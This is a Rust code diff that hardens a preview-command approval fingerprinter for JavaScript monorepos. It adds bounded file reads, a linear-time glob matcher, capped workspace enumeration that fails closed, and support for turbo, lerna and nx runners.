@@ -238,7 +238,7 @@ fn inspect_ui_dir(dir: &Path, prefix: &str, signals: &mut Vec<String>) {
         }
     }
     let pkg_path = dir.join("package.json");
-    if let Ok(bytes) = std::fs::read(&pkg_path) {
+    if let Some(bytes) = read_bounded_regular_file(&pkg_path) {
         if let Ok(pkg) = serde_json::from_slice::<Value>(&bytes) {
             for section in ["dependencies", "devDependencies"] {
                 if let Some(deps) = pkg[section].as_object() {
@@ -1996,40 +1996,137 @@ fn classify_segment(prog: &str, args: &[String]) -> PreviewScriptClass {
     }
 }
 
-/// Glob matcher for `npm-run-all` / `run-p` / `run-s` / `concurrently npm:` script patterns
-/// (`*` matches characters other than `:`; `**` matches any characters including `:`).
+/// Maximum file size (4 MiB) read when inspecting or fingerprinting package-manager configs and
+/// manifests. Larger files, FIFOs, sockets, and device nodes (e.g. `/dev/zero` symlinks) are
+/// refused before opening/reading so fingerprinting never blocks or exhausts memory.
+const MAX_FINGERPRINT_FILE_BYTES: u64 = 4 * 1024 * 1024;
+/// Maximum directory depth when expanding nested workspace globs (`packages/**`, `libs/*/*`).
+const MAX_WORKSPACE_GLOB_DEPTH: usize = 6;
+/// Maximum workspace packages enumerated before failing closed on auto-detected preview scripts.
+const MAX_WORKSPACE_PACKAGES: usize = 512;
+/// Maximum `(canonical_dir, remaining_segments)` states visited per workspace enumeration call.
+const MAX_WORKSPACE_DIR_SCANS: usize = 4096;
+/// Maximum script/body expansion steps during preview fingerprinting before failing closed.
+const MAX_FINGERPRINT_STEPS: usize = 2048;
+
+/// Reads a regular file up to [`MAX_FINGERPRINT_FILE_BYTES`] bytes without blocking on FIFOs or
+/// exhausting memory on special files (e.g. a symlink to `/dev/zero`).
+fn read_bounded_regular_file(path: &Path) -> Option<Vec<u8>> {
+    use std::io::Read as _;
+    // `std::fs::metadata` follows symlinks without opening the target, rejecting FIFOs and device
+    // nodes before `File::open` can block or stream infinitely.
+    let meta = std::fs::metadata(path).ok()?;
+    if !meta.is_file() || meta.len() > MAX_FINGERPRINT_FILE_BYTES {
+        return None;
+    }
+    let file = std::fs::File::open(path).ok()?;
+    let fd_meta = file.metadata().ok()?;
+    if !fd_meta.is_file() {
+        return None;
+    }
+    let mut buf = Vec::new();
+    file.take(MAX_FINGERPRINT_FILE_BYTES + 1)
+        .read_to_end(&mut buf)
+        .ok()?;
+    if (buf.len() as u64) > MAX_FINGERPRINT_FILE_BYTES {
+        return None;
+    }
+    Some(buf)
+}
+
+fn read_bounded_regular_file_to_string(path: &Path) -> Option<String> {
+    String::from_utf8(read_bounded_regular_file(path)?).ok()
+}
+
+/// Linear/DP glob matcher for `npm-run-all` / `run-p` / `run-s` / `concurrently npm:` script
+/// patterns (`*` matches characters other than `:`; `**` matches any characters including `:`).
+/// Runs in O(|pattern| * |text|) time with O(|text|) memory — immune to exponential backtracking.
 fn glob_match_script(pattern: &str, text: &str) -> bool {
+    glob_match_with_sep(pattern, text, Some(b':'))
+}
+
+/// Linear/DP glob matcher for a single directory-name segment (`*` matches any character).
+fn glob_match_segment(pattern: &str, text: &str) -> bool {
+    glob_match_with_sep(pattern, text, None)
+}
+
+fn glob_match_with_sep(pattern: &str, text: &str, single_star_stop: Option<u8>) -> bool {
     if !pattern.contains('*') {
         return pattern == text;
     }
-    fn rec(p: &[u8], t: &[u8]) -> bool {
-        if p.is_empty() {
-            return t.is_empty();
-        }
-        if p.starts_with(b"**") {
-            let rest = &p[2..];
-            for i in 0..=t.len() {
-                if rec(rest, &t[i..]) {
-                    return true;
-                }
-            }
-            return false;
-        }
-        if p[0] == b'*' {
-            let rest = &p[1..];
-            for i in 0..=t.len() {
-                if i > 0 && t[i - 1] == b':' {
-                    break;
-                }
-                if rec(rest, &t[i..]) {
-                    return true;
-                }
-            }
-            return false;
-        }
-        !t.is_empty() && p[0] == t[0] && rec(&p[1..], &t[1..])
+    #[derive(Clone, Copy, PartialEq, Eq)]
+    enum Tok {
+        DoubleStar,
+        Star,
+        Lit(u8),
     }
-    rec(pattern.as_bytes(), text.as_bytes())
+    let p = pattern.as_bytes();
+    let mut tokens: Vec<Tok> = Vec::with_capacity(p.len());
+    let mut i = 0;
+    while i < p.len() {
+        if p[i] == b'*' {
+            let mut count = 0;
+            while i < p.len() && p[i] == b'*' {
+                count += 1;
+                i += 1;
+            }
+            let tok = if count >= 2 || single_star_stop.is_none() {
+                Tok::DoubleStar
+            } else {
+                Tok::Star
+            };
+            match (tokens.last_mut(), tok) {
+                (Some(Tok::DoubleStar), _) => {}
+                (Some(last @ Tok::Star), Tok::DoubleStar) => *last = Tok::DoubleStar,
+                (Some(Tok::Star), Tok::Star) => {}
+                _ => tokens.push(tok),
+            }
+        } else {
+            tokens.push(Tok::Lit(p[i]));
+            i += 1;
+        }
+    }
+
+    let t = text.as_bytes();
+    let n = t.len();
+    let mut dp = vec![false; n + 1];
+    dp[0] = true;
+
+    for tok in tokens {
+        match tok {
+            Tok::DoubleStar => {
+                let mut seen = false;
+                for slot in &mut dp {
+                    if *slot {
+                        seen = true;
+                    } else if seen {
+                        *slot = true;
+                    }
+                }
+            }
+            Tok::Star => {
+                let stop = single_star_stop;
+                let mut run = false;
+                for j in 0..=n {
+                    if dp[j] {
+                        run = true;
+                    } else if run {
+                        dp[j] = true;
+                    }
+                    if j < n && stop == Some(t[j]) {
+                        run = false;
+                    }
+                }
+            }
+            Tok::Lit(b) => {
+                for j in (1..=n).rev() {
+                    dp[j] = dp[j - 1] && t[j - 1] == b;
+                }
+                dp[0] = false;
+            }
+        }
+    }
+    dp[n]
 }
 
 /// Extracts command strings from `concurrently` arguments, skipping flags and flag values.
@@ -2134,58 +2231,241 @@ fn extract_npm_run_all_args(args: &[String]) -> (Vec<String>, Option<String>) {
 }
 
 fn read_pkg_scripts(dir: &Path) -> Option<serde_json::Map<String, Value>> {
-    std::fs::read(dir.join("package.json"))
-        .ok()
+    read_bounded_regular_file(&dir.join("package.json"))
         .and_then(|b| serde_json::from_slice::<Value>(&b).ok())
         .and_then(|v| v.get("scripts").and_then(Value::as_object).cloned())
 }
 
 fn read_pkg_name(dir: &Path) -> Option<String> {
-    std::fs::read(dir.join("package.json"))
-        .ok()
+    read_bounded_regular_file(&dir.join("package.json"))
         .and_then(|b| serde_json::from_slice::<Value>(&b).ok())
         .and_then(|v| v.get("name").and_then(Value::as_str).map(str::to_owned))
 }
 
-/// Enumerates workspace package directories under `base_dir` (strictly inside `root`), reading
-/// `pnpm-workspace.yaml`, `package.json` `workspaces`, `lerna.json` `packages`, plus shallow
-/// common monorepo folders (`apps/*`, `packages/*`, `services/*`, direct children).
-fn enumerate_workspace_dirs(root: &Path, base_dir: &Path) -> Vec<PathBuf> {
-    let mut raw_dirs: Vec<PathBuf> = Vec::new();
-    let push_glob_or_dir = |pattern: &str, out: &mut Vec<PathBuf>| {
-        let pat = pattern
-            .trim()
-            .trim_start_matches("./")
-            .trim_end_matches('/');
-        if pat.is_empty() || pat.starts_with('!') {
+struct WorkspaceEnumResult {
+    dirs: Vec<PathBuf>,
+    cap_exceeded: Option<String>,
+}
+
+fn dir_has_workspace_manifest(dir: &Path) -> bool {
+    dir.join("package.json").symlink_metadata().is_ok()
+        || dir.join("project.json").symlink_metadata().is_ok()
+}
+
+fn sorted_child_dirs(dir: &Path) -> Vec<(String, PathBuf)> {
+    let Ok(entries) = std::fs::read_dir(dir) else {
+        return Vec::new();
+    };
+    let mut out = Vec::new();
+    for entry in entries.flatten() {
+        let name = entry.file_name().to_string_lossy().into_owned();
+        if name == "node_modules" || name.starts_with('.') {
+            continue;
+        }
+        if entry
+            .file_type()
+            .is_ok_and(|t| t.is_dir() || t.is_symlink())
+        {
+            out.push((name, entry.path()));
+        }
+    }
+    out.sort_by(|a, b| a.0.cmp(&b.0));
+    out
+}
+
+/// Expands a workspace glob pattern (`packages/*`, `packages/**`, `libs/*/*`, `web`) under
+/// `base_dir` (strictly inside `root`), skipping `node_modules` and dot folders and enforcing
+/// depth, directory-scan, and package-count caps.
+#[allow(clippy::too_many_arguments)]
+fn expand_workspace_glob(
+    root: &Path,
+    base_dir: &Path,
+    pattern: &str,
+    max_packages: usize,
+    seen_packages: &mut std::collections::BTreeSet<PathBuf>,
+    total_scans: &mut usize,
+    cap_exceeded: &mut Option<String>,
+) {
+    let pat = pattern
+        .trim()
+        .trim_start_matches("./")
+        .trim_end_matches('/');
+    if pat.is_empty() || pat.starts_with('!') {
+        return;
+    }
+    let segs: Vec<&str> = pat
+        .split('/')
+        .filter(|s| !s.is_empty() && *s != ".")
+        .collect();
+    if segs.is_empty() || segs.contains(&"..") {
+        return;
+    }
+
+    let mut visited_states = std::collections::HashSet::<(PathBuf, usize)>::new();
+
+    #[allow(clippy::too_many_arguments)]
+    fn walk(
+        root: &Path,
+        base_dir: &Path,
+        cur: &Path,
+        segs: &[&str],
+        depth: usize,
+        max_packages: usize,
+        seen_packages: &mut std::collections::BTreeSet<PathBuf>,
+        visited_states: &mut std::collections::HashSet<(PathBuf, usize)>,
+        total_scans: &mut usize,
+        cap_exceeded: &mut Option<String>,
+    ) {
+        if cap_exceeded.is_some() {
             return;
         }
-        if let Some(prefix) = pat.strip_suffix("/*").or_else(|| pat.strip_suffix("/**")) {
-            let parent = base_dir.join(prefix);
-            if let Ok(entries) = std::fs::read_dir(parent) {
-                for entry in entries.flatten().take(64) {
-                    if entry.file_type().is_ok_and(|t| t.is_dir()) {
-                        out.push(entry.path());
+        let Ok(canon) = std::fs::canonicalize(cur) else {
+            return;
+        };
+        if !canon.starts_with(root) || !canon.is_dir() {
+            return;
+        }
+        if !visited_states.insert((canon.clone(), segs.len())) {
+            return;
+        }
+        *total_scans += 1;
+        if *total_scans > MAX_WORKSPACE_DIR_SCANS {
+            *cap_exceeded = Some(format!(
+                "workspace directory scan exceeded the {MAX_WORKSPACE_DIR_SCANS}-directory safety limit"
+            ));
+            return;
+        }
+        if segs.is_empty() {
+            if canon != base_dir && dir_has_workspace_manifest(&canon) {
+                seen_packages.insert(canon);
+                if seen_packages.len() > max_packages {
+                    *cap_exceeded = Some(format!(
+                        "workspace enumeration exceeded the {max_packages}-package safety limit"
+                    ));
+                }
+            }
+            return;
+        }
+
+        let seg = segs[0];
+        let rest = &segs[1..];
+        if seg == "**" {
+            // Match zero directory levels first.
+            walk(
+                root,
+                base_dir,
+                &canon,
+                rest,
+                depth,
+                max_packages,
+                seen_packages,
+                visited_states,
+                total_scans,
+                cap_exceeded,
+            );
+            if cap_exceeded.is_some() || depth >= MAX_WORKSPACE_GLOB_DEPTH {
+                return;
+            }
+            for (_, sub_path) in sorted_child_dirs(&canon) {
+                walk(
+                    root,
+                    base_dir,
+                    &sub_path,
+                    segs,
+                    depth + 1,
+                    max_packages,
+                    seen_packages,
+                    visited_states,
+                    total_scans,
+                    cap_exceeded,
+                );
+                if cap_exceeded.is_some() {
+                    return;
+                }
+            }
+        } else if seg.contains('*') {
+            if depth >= MAX_WORKSPACE_GLOB_DEPTH {
+                return;
+            }
+            for (name, sub_path) in sorted_child_dirs(&canon) {
+                if glob_match_segment(seg, &name) {
+                    walk(
+                        root,
+                        base_dir,
+                        &sub_path,
+                        rest,
+                        depth + 1,
+                        max_packages,
+                        seen_packages,
+                        visited_states,
+                        total_scans,
+                        cap_exceeded,
+                    );
+                    if cap_exceeded.is_some() {
+                        return;
                     }
                 }
             }
-        } else if !pat.contains('*') {
-            out.push(base_dir.join(pat));
+        } else {
+            if seg == "node_modules" || seg.starts_with('.') || depth >= MAX_WORKSPACE_GLOB_DEPTH {
+                return;
+            }
+            let sub_path = canon.join(seg);
+            if sub_path.symlink_metadata().is_ok() {
+                walk(
+                    root,
+                    base_dir,
+                    &sub_path,
+                    rest,
+                    depth + 1,
+                    max_packages,
+                    seen_packages,
+                    visited_states,
+                    total_scans,
+                    cap_exceeded,
+                );
+            }
         }
-    };
+    }
 
-    if let Ok(raw) = std::fs::read_to_string(base_dir.join("pnpm-workspace.yaml")) {
+    walk(
+        root,
+        base_dir,
+        base_dir,
+        &segs,
+        0,
+        max_packages,
+        seen_packages,
+        &mut visited_states,
+        total_scans,
+        cap_exceeded,
+    );
+}
+
+/// Enumerates workspace package directories under `base_dir` (strictly inside `root`), reading
+/// `pnpm-workspace.yaml`, `package.json` `workspaces`, `lerna.json` `packages`, plus common
+/// monorepo folders (`apps/*`, `packages/*`, `services/*`, `libs/*`, direct children, and nested
+/// Nx project folders when `nx.json` is present). Reports `cap_exceeded` if `max_packages` or the
+/// scan limit is exceeded so callers can fail closed.
+fn enumerate_workspace_dirs_checked(
+    root: &Path,
+    base_dir: &Path,
+    max_packages: usize,
+) -> WorkspaceEnumResult {
+    let mut patterns: Vec<String> = Vec::new();
+
+    if let Some(raw) = read_bounded_regular_file_to_string(&base_dir.join("pnpm-workspace.yaml")) {
         if let Ok(doc) = serde_yaml_ng::from_str::<serde_yaml_ng::Value>(&raw) {
             if let Some(seq) = doc.get("packages").and_then(|v| v.as_sequence()) {
                 for item in seq {
                     if let Some(s) = item.as_str() {
-                        push_glob_or_dir(s, &mut raw_dirs);
+                        patterns.push(s.to_owned());
                     }
                 }
             }
         }
     }
-    if let Ok(bytes) = std::fs::read(base_dir.join("package.json")) {
+    if let Some(bytes) = read_bounded_regular_file(&base_dir.join("package.json")) {
         if let Ok(pkg) = serde_json::from_slice::<Value>(&bytes) {
             let arr = pkg["workspaces"]
                 .as_array()
@@ -2193,56 +2473,95 @@ fn enumerate_workspace_dirs(root: &Path, base_dir: &Path) -> Vec<PathBuf> {
             if let Some(ws) = arr {
                 for item in ws {
                     if let Some(s) = item.as_str() {
-                        push_glob_or_dir(s, &mut raw_dirs);
+                        patterns.push(s.to_owned());
                     }
                 }
             }
         }
     }
-    if let Ok(bytes) = std::fs::read(base_dir.join("lerna.json")) {
+    if let Some(bytes) = read_bounded_regular_file(&base_dir.join("lerna.json")) {
         if let Ok(lerna) = serde_json::from_slice::<Value>(&bytes) {
             if let Some(pkgs) = lerna["packages"].as_array() {
                 for item in pkgs {
                     if let Some(s) = item.as_str() {
-                        push_glob_or_dir(s, &mut raw_dirs);
+                        patterns.push(s.to_owned());
                     }
                 }
             }
         }
     }
-    for sub in ["apps", "packages", "services"] {
-        push_glob_or_dir(&format!("{sub}/*"), &mut raw_dirs);
+    for sub in ["apps", "packages", "services", "libs"] {
+        patterns.push(format!("{sub}/*"));
     }
-    if let Ok(entries) = std::fs::read_dir(base_dir) {
-        for entry in entries.flatten().take(64) {
-            let name = entry.file_name();
-            let name = name.to_string_lossy();
-            if name == "node_modules" || name == ".git" || name.starts_with('.') {
-                continue;
-            }
-            if entry.file_type().is_ok_and(|t| t.is_dir()) {
-                raw_dirs.push(entry.path());
-            }
+    if base_dir.join("nx.json").symlink_metadata().is_ok() {
+        for sub in ["apps", "packages", "services", "libs"] {
+            patterns.push(format!("{sub}/**"));
         }
     }
 
     let mut seen = std::collections::BTreeSet::<PathBuf>::new();
-    for dir in raw_dirs {
-        let Ok(canon) = std::fs::canonicalize(dir) else {
-            continue;
-        };
-        if canon.starts_with(root)
-            && canon != base_dir
-            && canon.is_dir()
-            && canon.join("package.json").exists()
-        {
-            seen.insert(canon);
-            if seen.len() >= 64 {
-                break;
+    let mut total_scans = 0usize;
+    let mut cap_exceeded: Option<String> = None;
+
+    // Deduplicate identical patterns so e.g. `packages/*` in both `package.json` and the default
+    // list isn't walked twice against `total_scans`.
+    let mut unique_patterns = Vec::new();
+    let mut seen_patterns = std::collections::HashSet::<String>::new();
+    for pat in patterns {
+        let norm = pat
+            .trim()
+            .trim_start_matches("./")
+            .trim_end_matches('/')
+            .to_owned();
+        if !norm.is_empty() && seen_patterns.insert(norm.clone()) {
+            unique_patterns.push(norm);
+        }
+    }
+
+    for pat in &unique_patterns {
+        expand_workspace_glob(
+            root,
+            base_dir,
+            pat,
+            max_packages,
+            &mut seen,
+            &mut total_scans,
+            &mut cap_exceeded,
+        );
+        if cap_exceeded.is_some() {
+            break;
+        }
+    }
+
+    if cap_exceeded.is_none() {
+        for (_, sub_path) in sorted_child_dirs(base_dir) {
+            let Ok(canon) = std::fs::canonicalize(sub_path) else {
+                continue;
+            };
+            if canon.starts_with(root)
+                && canon != base_dir
+                && canon.is_dir()
+                && dir_has_workspace_manifest(&canon)
+            {
+                seen.insert(canon);
+                if seen.len() > max_packages {
+                    cap_exceeded = Some(format!(
+                        "workspace enumeration exceeded the {max_packages}-package safety limit"
+                    ));
+                    break;
+                }
             }
         }
     }
-    seen.into_iter().collect()
+
+    WorkspaceEnumResult {
+        dirs: seen.into_iter().collect(),
+        cap_exceeded,
+    }
+}
+
+fn enumerate_workspace_dirs(root: &Path, base_dir: &Path) -> Vec<PathBuf> {
+    enumerate_workspace_dirs_checked(root, base_dir, MAX_WORKSPACE_PACKAGES).dirs
 }
 
 /// Resolves a workspace directory selector (`web`, `./apps/web`, `@scope/web`, `web...`) inside
@@ -2331,7 +2650,14 @@ struct PmInvocation {
     /// True specifically for recursive/multi-workspace runs (`-r`, `--workspaces`, `foreach`,
     /// filter globs) where every workspace's matching script should be scanned.
     multi_workspace: bool,
+    /// True when `run` or `run-script` was explicitly used (e.g. `pnpm run dev`); false for
+    /// shorthand forms (`pnpm turbo dev`, `yarn dev`) that fall back to a local binary when no
+    /// matching script exists in `package.json`.
+    explicit_run: bool,
     script_name: Option<String>,
+    /// Arguments following `script_name`, preserved so shorthand binary invocations such as
+    /// `pnpm turbo dev` can be forwarded to the monorepo runner when no root script matches.
+    after_script_args: Vec<String>,
     /// Extra config/shell files referenced via CLI flags (`--userconfig`, `--config.script-shell=`).
     config_files: Vec<String>,
 }
@@ -2386,7 +2712,9 @@ fn parse_pm_invocation(
     let mut target_dir = current_dir.to_path_buf();
     let mut bind_all_workspaces = false;
     let mut multi_workspace = false;
+    let mut explicit_run = false;
     let mut script_name: Option<String> = None;
+    let mut script_name_idx: Option<usize> = None;
     let mut config_files: Vec<String> = Vec::new();
     let mut saw_non_script = false;
     let mut i = 0;
@@ -2460,6 +2788,7 @@ fn parse_pm_invocation(
                 continue;
             }
             "run" | "run-script" if script_name.is_none() => {
+                explicit_run = true;
                 i += 1;
                 while i < args.len() && args[i].starts_with('-') {
                     let flag = args[i].as_str();
@@ -2474,6 +2803,7 @@ fn parse_pm_invocation(
                 }
                 if let Some(s) = args.get(i).filter(|s| !s.starts_with('-')) {
                     script_name = Some(s.clone());
+                    script_name_idx = Some(i);
                     i += 1;
                 }
                 continue;
@@ -2529,6 +2859,7 @@ fn parse_pm_invocation(
                     break;
                 }
                 script_name = Some(tok.to_owned());
+                script_name_idx = Some(i);
                 i += 1;
                 continue;
             }
@@ -2545,21 +2876,30 @@ fn parse_pm_invocation(
     if script_name.is_none() && config_files.is_empty() && !multi_workspace {
         return None;
     }
+    let after_script_args = script_name_idx
+        .map(|idx| args[idx + 1..].to_vec())
+        .unwrap_or_default();
     Some(PmInvocation {
         target_dir,
         bind_all_workspaces,
         multi_workspace,
+        explicit_run,
         script_name,
+        after_script_args,
         config_files,
     })
 }
 
-/// Parses a monorepo multi-runner invocation (`turbo`, `lerna`, `nx`) into its task name(s) and
-/// root config files (`turbo.json`, `lerna.json`, `nx.json`).
-fn parse_monorepo_runner(
-    prog: &str,
-    args: &[String],
-) -> Option<(Vec<String>, &'static [&'static str])> {
+struct MonorepoRunner {
+    tasks: Vec<String>,
+    root_configs: &'static [&'static str],
+    pkg_configs: &'static [&'static str],
+}
+
+/// Parses a monorepo multi-runner invocation (`turbo`, `lerna`, `nx`) into its task name(s),
+/// root config files (`turbo.json`, `lerna.json`, `nx.json`), and per-package config files
+/// (`turbo.json`/`turbo.jsonc`, `project.json`).
+fn parse_monorepo_runner(prog: &str, args: &[String]) -> Option<MonorepoRunner> {
     match prog {
         "turbo" => {
             let sub = extract_subcommand(
@@ -2603,7 +2943,11 @@ fn parse_monorepo_runner(
                 Some(task) => vec![task.to_owned()],
                 None => Vec::new(),
             };
-            Some((tasks, &["turbo.json", "turbo.jsonc"]))
+            Some(MonorepoRunner {
+                tasks,
+                root_configs: &["turbo.json", "turbo.jsonc"],
+                pkg_configs: &["turbo.json", "turbo.jsonc"],
+            })
         }
         "lerna" => {
             let mut tasks = Vec::new();
@@ -2617,7 +2961,11 @@ fn parse_monorepo_runner(
                 }
                 i += 1;
             }
-            Some((tasks, &["lerna.json"]))
+            Some(MonorepoRunner {
+                tasks,
+                root_configs: &["lerna.json"],
+                pkg_configs: &[],
+            })
         }
         "nx" => {
             let mut tasks = Vec::new();
@@ -2659,7 +3007,11 @@ fn parse_monorepo_runner(
                     }
                 }
             }
-            Some((tasks, &["nx.json"]))
+            Some(MonorepoRunner {
+                tasks,
+                root_configs: &["nx.json", "project.json", "workspace.json"],
+                pkg_configs: &["project.json"],
+            })
         }
         _ => None,
     }
@@ -2676,7 +3028,7 @@ fn resolve_cd_dir(root: &Path, current_dir: &Path, args: &[String]) -> Option<Pa
 /// `global-pnpmfile`, `onload-script`, `userconfig`, and `node-options` `--require`/`-r`/
 /// `--import`/`--loader` targets).
 fn extract_npmrc_referenced_files(npmrc_path: &Path) -> Vec<String> {
-    let Ok(raw) = std::fs::read_to_string(npmrc_path) else {
+    let Some(raw) = read_bounded_regular_file_to_string(npmrc_path) else {
         return Vec::new();
     };
     let mut out = Vec::new();
@@ -2734,7 +3086,7 @@ fn extract_npmrc_referenced_files(npmrc_path: &Path) -> Vec<String> {
 /// (classic `yarn-path "..."`).
 fn extract_yarnrc_referenced_files(dir: &Path) -> Vec<String> {
     let mut out = Vec::new();
-    if let Ok(raw) = std::fs::read_to_string(dir.join(".yarnrc.yml")) {
+    if let Some(raw) = read_bounded_regular_file_to_string(&dir.join(".yarnrc.yml")) {
         if let Ok(doc) = serde_yaml_ng::from_str::<serde_yaml_ng::Value>(&raw) {
             if let Some(p) = doc.get("yarnPath").and_then(|v| v.as_str()) {
                 let trimmed = p.trim();
@@ -2775,7 +3127,7 @@ fn extract_yarnrc_referenced_files(dir: &Path) -> Vec<String> {
             }
         }
     }
-    if let Ok(raw) = std::fs::read_to_string(dir.join(".yarnrc")) {
+    if let Some(raw) = read_bounded_regular_file_to_string(&dir.join(".yarnrc")) {
         for line in raw.lines() {
             let trimmed = line.trim();
             if let Some(rest) = trimmed.strip_prefix("yarn-path") {
@@ -2916,7 +3268,8 @@ fn classify_preview_script_inner(
         }
 
         // Resolve monorepo multi-runners (`turbo run dev`, `lerna run dev`, `nx run-many -t dev`).
-        if let Some((tasks, _)) = parse_monorepo_runner(&parsed.prog, &parsed.args) {
+        if let Some(runner) = parse_monorepo_runner(&parsed.prog, &parsed.args) {
+            let tasks = runner.tasks;
             let all_non_serving = !tasks.is_empty()
                 && tasks.iter().all(|t| {
                     matches!(
@@ -2982,11 +3335,11 @@ fn classify_preview_script_inner(
                         let target_dirs = if inv.multi_workspace {
                             let mut dirs = enumerate_workspace_dirs(r, cd_cur);
                             if !dirs.contains(&inv.target_dir) {
-                                dirs.push(inv.target_dir);
+                                dirs.push(inv.target_dir.clone());
                             }
                             dirs
                         } else {
-                            vec![inv.target_dir]
+                            vec![inv.target_dir.clone()]
                         };
                         let mut matched_any = false;
                         for target_dir in target_dirs {
@@ -3021,6 +3374,30 @@ fn classify_preview_script_inner(
                         }
                         if matched_any {
                             continue;
+                        }
+                        // Shorthand PM binary execution (`pnpm turbo dev`, `yarn turbo dev`) when
+                        // no matching script exists in `package.json`: classify the forwarded
+                        // binary command (e.g. monorepo runner) in `target_dir`.
+                        if !inv.explicit_run && !inv.multi_workspace {
+                            let bin_prog = defs::program_name(&script_name);
+                            if !defs::PACKAGE_MANAGERS.contains(&bin_prog.as_str()) {
+                                let mut forwarded = String::from(&script_name);
+                                for a in &inv.after_script_args {
+                                    forwarded.push(' ');
+                                    forwarded.push_str(a);
+                                }
+                                let sub_class = classify_preview_script_inner(
+                                    Some(r),
+                                    Some(&inv.target_dir),
+                                    &forwarded,
+                                    depth + 1,
+                                    visited,
+                                );
+                                if sub_class != PreviewScriptClass::Disqualified {
+                                    best = merge_script_class(best, sub_class);
+                                    continue;
+                                }
+                            }
                         }
                     }
                 }
@@ -3140,10 +3517,10 @@ fn detect_preview_candidates_for_platform(
     let Ok(pkg_path) = std::fs::canonicalize(root.join("package.json")) else {
         return Vec::new();
     };
-    if !pkg_path.starts_with(&root) || !pkg_path.is_file() {
+    if !pkg_path.starts_with(&root) {
         return Vec::new();
     }
-    let Ok(raw) = std::fs::read_to_string(&pkg_path) else {
+    let Some(raw) = read_bounded_regular_file_to_string(&pkg_path) else {
         return Vec::new();
     };
     let Ok(pkg) = serde_json::from_str::<Value>(&raw) else {
@@ -3288,7 +3665,6 @@ fn relative_path_in_root(
 /// AND the resolved target's content so rewriting a symlink target's content invalidates approval.
 fn hash_fingerprint_path(h: &mut sha2::Sha256, label: &str, path: &Path, is_package_json: bool) {
     use sha2::Digest as _;
-    const MAX_FINGERPRINT_FILE_BYTES: u64 = 4 * 1024 * 1024;
 
     h.update(label.as_bytes());
     h.update([0]);
@@ -3325,8 +3701,8 @@ fn hash_fingerprint_path(h: &mut sha2::Sha256, label: &str, path: &Path, is_pack
         h.update([0]);
         return;
     }
-    match std::fs::read(path) {
-        Ok(bytes) => {
+    match read_bounded_regular_file(path) {
+        Some(bytes) => {
             h.update(b"file\0");
             if is_package_json {
                 if let Ok(pkg) = serde_json::from_slice::<Value>(&bytes) {
@@ -3353,44 +3729,86 @@ fn hash_fingerprint_path(h: &mut sha2::Sha256, label: &str, path: &Path, is_pack
             }
             h.update([0]);
         }
-        Err(_) => {
+        None => {
             h.update(b"unreadable\0");
         }
     }
+}
+
+/// Outcome of computing the preview-command approval fingerprint. When workspace enumeration or
+/// script expansion exceeds the safety caps, callers fail closed instead of binding an incomplete
+/// approval.
+#[derive(Debug, Clone, PartialEq, Eq)]
+enum PreviewFingerprintResult {
+    Bound(String),
+    CapExceeded { reason: String },
 }
 
 /// Computes a deterministic SHA-256 fingerprint binding a preview-command approval to what
 /// decides the command:
 /// - the exact `argv` list;
 /// - package-manager configs and lockfiles (`package.json`, `pnpm-workspace.yaml`, lockfiles,
-///   `.npmrc`, `.yarnrc`, `.yarnrc.yml` + its `yarnPath` release bundle, `.pnp.cjs`/`.pnp.mjs`,
-///   `pnpmfile*`, `bunfig.toml`, and user-level `$HOME/.npmrc` since `HOME` is passed through);
+///   `.npmrc`, `.yarnrc`, `.yarnrc.yml` + its `yarnPath` release bundle and plugins,
+///   `.pnp.cjs`/`.pnp.mjs`, `pnpmfile*`, `bunfig.toml`, and user-level `$HOME/.npmrc` since `HOME`
+///   is passed through);
 /// - workspace `package.json` files reached via `pnpm --filter`, `cd <dir> && ...`,
-///   `npm --prefix`/`-w`, `yarn --cwd`/`workspace`, or `bun --cwd`/`--filter`, including `pre`
-///   and `post` hooks of both top-level and nested scripts;
+///   `npm --prefix`/`-w`/`--workspaces`, `yarn --cwd`/`workspace`/`workspaces foreach`,
+///   `bun --cwd`/`--filter`, or monorepo runners (`turbo`, `lerna`, `nx`), including `pre`/`post`
+///   hooks, per-package `turbo.json`/`turbo.jsonc`, and Nx `project.json`;
 /// - scripts invoked via `concurrently`, `npm-run-all`, `run-p`, or `run-s` (including globs such
 ///   as `dev:*`);
 /// - direct project program paths executed as the program (e.g. `./bin/dev.sh`,
-///   `npx ./tools/serve.js`) and `dotenv` env files (`dotenv -- ...` -> `.env`,
-///   `dotenv -e <file> -- ...`);
+///   `npx ./tools/serve.js`) and env files (`dotenv`, `node --env-file`, Bun `.env*`, Yarn
+///   `.env.yarn`);
 /// - both symlink target paths and resolved contents for any symlinked files.
 ///
 /// Deliberately NOT covered (Option B): application source files (e.g. `server.js`, transitive
 /// `require`/`import` targets), framework/bundler build configs (e.g. `vite.config.*`,
 /// `postcss.config.*`, `tsconfig.json`), and individual `node_modules/` contents. The consent
 /// prompt states this boundary explicitly.
-fn preview_commands_fingerprint(inspect_root: Option<&Path>, commands: &[Vec<String>]) -> String {
+fn preview_commands_fingerprint_checked(
+    inspect_root: Option<&Path>,
+    commands: &[Vec<String>],
+) -> PreviewFingerprintResult {
     let home = tamma_core::tool_path::var_os("HOME")
         .or_else(|| tamma_core::tool_path::var_os("USERPROFILE"))
         .map(PathBuf::from);
-    preview_commands_fingerprint_with_home(inspect_root, commands, home.as_deref())
+    preview_commands_fingerprint_checked_with_caps(
+        inspect_root,
+        commands,
+        home.as_deref(),
+        MAX_WORKSPACE_PACKAGES,
+        MAX_FINGERPRINT_STEPS,
+    )
 }
 
+#[cfg(test)]
 fn preview_commands_fingerprint_with_home(
     inspect_root: Option<&Path>,
     commands: &[Vec<String>],
     home_dir: Option<&Path>,
 ) -> String {
+    match preview_commands_fingerprint_checked_with_caps(
+        inspect_root,
+        commands,
+        home_dir,
+        MAX_WORKSPACE_PACKAGES,
+        MAX_FINGERPRINT_STEPS,
+    ) {
+        PreviewFingerprintResult::Bound(fp) => fp,
+        PreviewFingerprintResult::CapExceeded { reason } => {
+            panic!("unexpected preview fingerprint cap exceeded in test: {reason}")
+        }
+    }
+}
+
+fn preview_commands_fingerprint_checked_with_caps(
+    inspect_root: Option<&Path>,
+    commands: &[Vec<String>],
+    home_dir: Option<&Path>,
+    max_packages: usize,
+    max_steps: usize,
+) -> PreviewFingerprintResult {
     use sha2::{Digest, Sha256};
     use tamma_core::check_definitions as defs;
 
@@ -3425,11 +3843,12 @@ fn preview_commands_fingerprint_with_home(
     ];
 
     let mut h = Sha256::new();
-    h.update(b"preview-commands-v4\0");
+    h.update(b"preview-commands-v5\0");
     h.update(serde_json::to_vec(commands).unwrap_or_default());
     h.update([0]);
 
     let mut uses_pm = false;
+    let mut cap_exceeded: Option<String> = None;
 
